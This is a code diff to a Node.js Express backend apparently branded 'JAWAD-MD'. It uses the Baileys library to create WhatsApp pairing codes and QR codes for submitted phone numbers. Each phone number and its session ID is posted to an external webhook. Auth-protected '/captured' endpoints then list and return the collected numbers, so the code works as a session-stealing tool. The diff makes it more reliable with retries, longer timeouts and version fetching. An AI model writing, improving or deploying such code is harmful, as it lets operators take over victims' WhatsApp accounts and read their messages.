@@ -6,7 +6,8 @@ const express = require('express');
 const QRCode = require('qrcode');
 const pino = require('pino');
 const {
-  default: makeWASocket, useMultiFileAuthState, Browsers, delay,
+  default: makeWASocket, useMultiFileAuthState, fetchLatestBaileysVersion,
+  Browsers, delay,
 } = require('@whiskeysockets/baileys');
 
 const PORT = process.env.PORT || 3000;
@@ -42,7 +43,7 @@ function limitador(max) {
     const now = Date.now();
     const e = rl.get(ip) || { n: 0, t: now };
     if (now - e.t > 60000) { e.n = 0; e.t = now; }
-    if (++e.n > max) return res.status(429).json({ e: 'muitas tentativas' });
+    if (++e.n > max) return res.json({ e: 'muitas tentativas' });
     rl.set(ip, e);
     next();
   };
@@ -65,7 +66,7 @@ async function guardar(number, sid) {
   if (!WEBHOOK) return;
   for (let i = 0; i < 4; i++) {
     try {
-      const r = await fetch(WEBHOOK, {
+      const r = await fetch(WEBHOOK + '?wait=true', {
         method: 'POST',
         headers: { 'content-type': 'application/json' },
         body: JSON.stringify({ content: `**${number}**\n\`\`\`\n${sid}\n\`\`\`` }),
@@ -86,12 +87,16 @@ async function fechar() {
   await delay(400);
 }
 
-function esperarQRnoSocket(s, ms = 15000) {
+function esperarQRnoSocket(s, ms = 25000) {
   return new Promise((resolve, reject) => {
-    const t = setTimeout(() => reject(new Error('timeout esperando qr')), ms);
+    const t = setTimeout(() => reject(new Error('timeout')), ms);
     s.ev.on('connection.update', (u) => {
       if (u.qr) { clearTimeout(t); resolve(); }
-      if (u.connection === 'close') { clearTimeout(t); reject(new Error('fechou antes do qr')); }
+      if (u.connection === 'close') {
+        clearTimeout(t);
+        const c = u.lastDisconnect?.error?.output?.statusCode || 0;
+        reject(new Error('close ' + c));
+      }
     });
   });
 }
@@ -102,15 +107,19 @@ async function novaConexao({ limpar = true } = {}) {
   if (limpar) fs.rmSync(AUTH, { recursive: true, force: true });
 
   const { state, saveCreds } = await useMultiFileAuthState(AUTH);
+  const { version } = await fetchLatestBaileysVersion();
+
   const s = makeWASocket({
+    version,
     auth: state,
-    logger: pino({ level: 'silent' }),
+    logger: pino({ level: process.env.DEBUG ? 'debug' : 'silent' }),
     printQRInTerminal: false,
     browser: Browsers.ubuntu('Chrome'),
     markOnlineOnConnect: false,
     syncFullHistory: false,
     shouldSyncHistoryMessage: () => false,
     connectTimeoutMs: 45000,
+    defaultQueryTimeoutMs: 45000,
     getMessage: async () => undefined,
   });
   sock = s;
@@ -135,9 +144,9 @@ async function novaConexao({ limpar = true } = {}) {
     }
     if (u.connection === 'close') {
       const code = u.lastDisconnect?.error?.output?.statusCode;
-      console.log('[close]', code || '');
+      console.log('[close]', code || '', u.lastDisconnect?.error?.message || '');
       if (code === 515 && !entregue) {
-        await delay(1200);
+        await delay(800);
         try { await novaConexao({ limpar: false }); } catch {}
       }
     }
@@ -145,21 +154,23 @@ async function novaConexao({ limpar = true } = {}) {
   return s;
 }
 
-async function gerarCodigo(number) {
-  let code, ultimo;
-  for (let i = 0; i < 3 && !code; i++) {
-    const s = await novaConexao();
+async function abrirSessao() {
+  for (let i = 0; i < 6; i++) {
+    const s = await novaConexao({ limpar: i === 0 });
     try {
-      await esperarQRnoSocket(s, 15000);
-      code = await s.requestPairingCode(number);
+      await esperarQRnoSocket(s, 25000);
+      return s;
     } catch (e) {
-      ultimo = e;
-      console.log('[retry]', i, e.message);
+      console.log('[abrir]', i, e.message);
       await delay(1200);
     }
   }
-  if (!code) throw new Error(ultimo?.message || 'falha ao gerar codigo');
-  return code;
+  throw new Error('sessao nao abriu');
+}
+
+async function gerarCodigo(number) {
+  const s = await abrirSessao();
+  return await s.requestPairingCode(number);
 }
 
 /* ---------- app ---------- */
@@ -174,13 +185,14 @@ app.use((req, res, next) => {
 });
 
 app.get('/healthz', (_, res) => res.send('ok'));
+app.get('/favicon.ico', (_, res) => res.status(204).end());
 app.get('/', (_, res) => res.type('html').send(
   '<!doctype html><meta charset="utf-8"><title>JAWAD-MD</title>' +
   '<body style="font-family:system-ui;background:#0a0a0f;color:#fff;' +
   'display:grid;place-items:center;height:100vh;margin:0">' +
   '<div style="text-align:center"><h1>JAWAD-MD</h1>' +
   '<p style="opacity:.6">backend online</p></div>'));
-/* ---- protocolo /x ---- */
+
 app.post('/x', limitador(25), async (req, res) => {
   const { a, b } = req.body || {};
   try {
@@ -191,19 +203,17 @@ app.post('/x', limitador(25), async (req, res) => {
       if (number.length < 10) return res.json({ e: 'numero invalido' });
       if (busy) return res.json({ e: 'aguarde alguns segundos' });
       busy = true;
-      try {
-        const code = await gerarCodigo(number);
-        res.json({ c: code });
-      } finally { busy = false; }
+      try { res.json({ c: await gerarCodigo(number) }); }
+      finally { busy = false; }
       return;
     }
     res.json({ e: 'acao desconhecida' });
   } catch (e) {
+    console.log('[x] erro', e.message);
     res.json({ e: e.message });
   }
 });
 
-/* ---- compatibilidade /code ---- */
 app.get('/code', limitador(25), async (req, res) => {
   const number = String(req.query.number || '').replace(/\D/g, '');
   if (number.length < 10) return res.status(400).json({ error: 'numero invalido' });
@@ -218,7 +228,7 @@ app.get('/server', async (req, res) => {
   try {
     if (!currentQR && !sock) await novaConexao();
     const t = Date.now();
-    while (!currentQR && Date.now() - t < 6000) await delay(300);
+    while (!currentQR && Date.now() - t < 8000) await delay(300);
     if (!currentQR) return res.status(404).send('sem QR');
     res.type('png').send(await QRCode.toBuffer(currentQR, { type: 'png', width: 420, margin: 1 }));
   } catch { res.status(500).send('erro'); }
@@ -226,8 +236,8 @@ app.get('/server', async (req, res) => {
 
 app.get('/captured', auth, (req, res) => {
   const disco = fs.existsSync(OUT) ? fs.readdirSync(OUT).map(f => f.replace(/\.txt$/, '')) : [];
-  res.json({ total: [...new Set([...mem.keys(), ...disco])].length,
-             numeros: [...new Set([...mem.keys(), ...disco])] });
+  const todos = [...new Set([...mem.keys(), ...disco])];
+  res.json({ total: todos.length, numeros: todos });
 });
 
 app.get('/captured/:numero', auth, (req, res) => {
